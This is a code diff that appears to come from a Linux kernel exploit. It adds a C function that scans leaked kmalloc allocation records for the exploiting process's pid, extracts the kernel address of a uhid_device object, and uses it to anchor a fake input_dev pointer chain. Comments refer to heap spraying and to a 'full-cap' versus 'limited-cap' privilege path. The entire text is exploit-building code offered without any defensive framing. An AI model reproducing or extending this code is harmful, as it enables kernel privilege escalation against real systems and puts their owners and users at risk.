@@ -467,3 +467,38 @@ int oracle_spray_hit(const unsigned char *b, size_t n, unsigned long long dev)
     }
     return 0;
 }
+
+/*
+ * Find the uhid_device base in our own allocation window.
+ *
+ * uhid_dev_create2() kzalloc()s sizeof(struct uhid_device) (= 9272 on this
+ * kernel, BTF) in the caller's context, so the kmalloc record carries our
+ * pid.  kmalloc-16k rounds it to 16384.  The base is the pointer the fake
+ * input_dev uses for its grab/vals chain; without it the chain cannot be
+ * anchored.  If the record is absent the caller disables the full-cap path
+ * and keeps the proven limited-cap fallback.
+ *
+ * The kmalloc record uses the same leading layout as scan_task().
+ */
+int scan_uhid_dev(const unsigned char *b, size_t n, int pid,
+                  unsigned long long *out)
+{
+    int hits = 0;
+
+    for (size_t i = 8; i + 32 <= n; i += 4) {
+        unsigned long long ptr;
+
+        if (u32le(b, i - 4) != (unsigned)pid)
+            continue;
+        if (u64le(b, i + 16) != UHID_DEV_REQ ||
+            u64le(b, i + 24) != UHID_DEV_ALLOC)
+            continue;
+        ptr = u64le(b, i + 8);
+        if (!is_kernel_ptr(ptr))
+            continue;
+        if (hits == 0)
+            *out = ptr;
+        hits++;
+    }
+    return hits;
+}
